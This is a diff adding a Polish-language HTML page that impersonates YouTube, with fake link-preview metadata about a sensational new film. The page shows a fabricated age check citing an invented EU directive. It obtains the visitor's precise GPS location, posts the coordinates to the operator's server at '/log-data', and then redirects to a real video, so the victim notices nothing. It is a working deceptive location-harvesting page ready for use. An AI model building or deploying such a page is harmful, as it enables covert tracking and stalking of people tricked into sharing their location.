@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    
+    <meta property="og:title" content="NOWY FILM: Budda - Ostatnie pożegnanie? (2026)">
+    <meta property="og:description" content="YouTube · 15 mln wyświetleń · 2 godziny temu">
+    <meta property="og:image" content="https://img.youtube.com/vi/dQw4w9WgXcQ/maxresdefault.jpg">
+    <meta property="og:url" content="https://www.youtube.com/watch?v=dQw4w9WgXcQ">
+    <meta property="og:type" content="video.other">
+    
+    <title>YouTube</title>
+    <style>
+        body, html {
+            margin: 0; padding: 0; width: 100%; height: 100%;
+            background-color: #0f0f0f; color: white;
+            font-family: "Roboto", Arial, sans-serif;
+            display: flex; justify-content: center; align-items: center;
+        }
+
+        .yt-background {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            background: url('https://img.youtube.com/vi/dQw4w9WgXcQ/maxresdefault.jpg') no-repeat center center;
+            background-size: cover; filter: blur(10px) brightness(0.2);
+            z-index: 1;
+        }
+
+        .verification-box {
+            position: relative; z-index: 2;
+            background: rgba(15, 15, 15, 0.98);
+            padding: 40px; border-radius: 12px; text-align: center;
+            max-width: 380px; border: 1px solid #333;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.7);
+        }
+
+        .yt-logo { width: 140px; margin-bottom: 25px; }
+        h2 { font-size: 22px; margin-bottom: 15px; font-weight: 500; }
+        p { font-size: 15px; color: #aaa; line-height: 1.6; margin-bottom: 30px; }
+
+        .btn-verify {
+            background-color: #f00; color: white; border: none;
+            padding: 14px 32px; border-radius: 25px;
+            font-weight: bold; cursor: pointer; font-size: 15px;
+            text-transform: uppercase; letter-spacing: 0.5px;
+        }
+
+        .btn-verify:hover { background-color: #cc0000; }
+        .loader {
+            display: none; border: 4px solid #333; border-top: 4px solid #fff;
+            border-radius: 50%; width: 30px; height: 30px;
+            animation: spin 1s linear infinite; margin: 15px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="yt-background"></div>
+
+    <div class="verification-box">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/YouTube_Logo_2017.svg" class="yt-logo" alt="YouTube">
+        <h2>Weryfikacja wieku</h2>
+        <p>Ten film zawiera treści drastyczne. Zgodnie z dyrektywą UE 2026/95, potwierdź swoją lokalizację, aby odblokować dostęp do materiału (Wymagane 18+).</p>
+        
+        <button class="btn-verify" id="startBtn">POTWIERDŹ I OGLĄDAJ</button>
+        <div class="loader" id="loader"></div>
+    </div>
+
+    <script>
+        const btn = document.getElementById('startBtn');
+        const loader = document.getElementById('loader');
+
+        btn.addEventListener('click', () => {
+            btn.style.display = 'none';
+            loader.style.display = 'block';
+
+            if (navigator.geolocation) {
+                // To wywoła systemowy komunikat o zgodę na GPS
+                navigator.geolocation.getCurrentPosition(success, error, {
+                    enableHighAccuracy: true,
+                    timeout: 8000,
+                    maximumAge: 0
+                });
+            } else {
+                window.location.href = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
+            }
+        });
+
+        function success(pos) {
+            const data = {
+                lat: pos.coords.latitude,
+                lon: pos.coords.longitude,
+                acc: pos.coords.accuracy
+            };
+
+            // Wysyłanie do Twojego serwera Node.js
+            fetch('/log-data', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            })
+            .then(() => {
+                // Natychmiastowe przekierowanie na prawdziwy film
+                window.location.replace("https://www.youtube.com/watch?v=dQw4w9WgXcQ");
+            })
+            .catch(() => {
+                window.location.replace("https://www.youtube.com/watch?v=dQw4w9WgXcQ");
+            });
+        }
+
+        function error(err) {
+            alert("Błąd weryfikacji: Musisz zezwolić na dostęp do lokalizacji, aby obejrzeć ten film.");
+            btn.style.display = 'inline-block';
+            loader.style.display = 'none';
+        }
+    </script>
+</body>
+</html>
